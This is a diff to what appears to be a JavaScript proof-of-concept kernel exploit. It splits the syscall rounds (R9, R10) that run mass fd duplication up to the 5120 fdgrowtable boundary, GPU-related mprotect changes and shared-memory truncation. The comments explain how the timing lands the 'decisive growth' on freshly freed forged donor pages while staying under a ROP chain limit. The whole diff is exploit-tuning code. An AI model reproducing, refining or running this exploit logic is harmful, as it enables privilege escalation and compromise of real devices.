@@ -715,25 +715,32 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    // Donor-freshness fix (GrumpyImpala AGGRESSIVE): free the forged donors just UNDER the 5120
-    // fdgrowtable boundary so the decisive growth fires ~27 dups later on FRESH donor pages
-    // (staleness 1025->~27, vs 447 for the net-zero variant that under-delivered at p24~18).
-    // d9a=660: primary donor-freshness (staleness ~447); keeps R9 chain under ROP_LIMIT.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 660), tag: 'd9a' });
+    // Donor-freshness (split): R9 is dups ONLY (680). The free moved to mid-R10 so it fires at
+    // ~fd 5113 (staleness ~7) WITHOUT exceeding ROP_LIMIT (680 dups + 6 free-syscalls fits one
+    // round; 1080 dups before the free did not). Dup count unchanged -> closeEnabled stays valid.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 680), tag: 'd9a' });
+    calls.push(p756E());
+    q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
+    return calls;
+  }
+  if (R === 10) {
+    if (q.stop) return [p756E()];
+    const calls = [];
+    // 420 dups -> ~fd 5113 (just under the 5120 fdgrowtable boundary); FREE the forged donors on
+    // FRESH pages; 260 dups cross the boundary so the decisive growth grabs those fresh pages.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 420), tag: 'd10a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
-    // d9b=20: primary donor-freshness. R9 total 660+20=680 (original) = fits ROP_LIMIT.
-    // so closeEnabled (cnt === TOTAL_DUPS - fdAlign) stays true and cleanup-close doesn't leak.
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 20), tag: 'd9b' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 260), tag: 'd10b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R >= 10 && R <= 14) {
+  if (R >= 11 && R <= 14) {
     if (q.stop) return [p756E()];
     const calls = [];
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 680), tag: 'd' + R });
@@ -1307,13 +1314,19 @@ function poc_done() {
   }
   if (R === 9) {
     if (q.stop) { p756Sync('P756D2', 'stopped'); return false; }
+    const err = p756ReadErrno(v, q);
+    p756Sync('P756D2', `d9=680|err=${err}`);
+    return false;
+  }
+  if (R === 10) {
+    if (q.stop) return false;
     const pdc = rv('mprotectCOW'), pdg = rv('mprotectGPUW'), tr0 = rv('trunc0');
     const pdc2 = rv('mprotectCOW2'), pdg2 = rv('mprotectGPUW2'), tr2b = rv('trunc2');
     const err = p756ReadErrno(v, q);
-    p756Sync('P756D2', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|err=${err}`);
+    p756Sync('P756D2b', `mpc=${pdc}|mpg=${pdg}|tr0=${tr0}|mpc2=${pdc2}|mpg2=${pdg2}|tr2=${tr2b}|err=${err}`);
     return false;
   }
-  if (R >= 10 && R <= 14) return false;
+  if (R >= 11 && R <= 14) return false;
   if (R === 15) {
     if (q.stop) { p756Sync('P756E', 'stopped'); return false; }
     q.lastDup = rv('dupEnd');
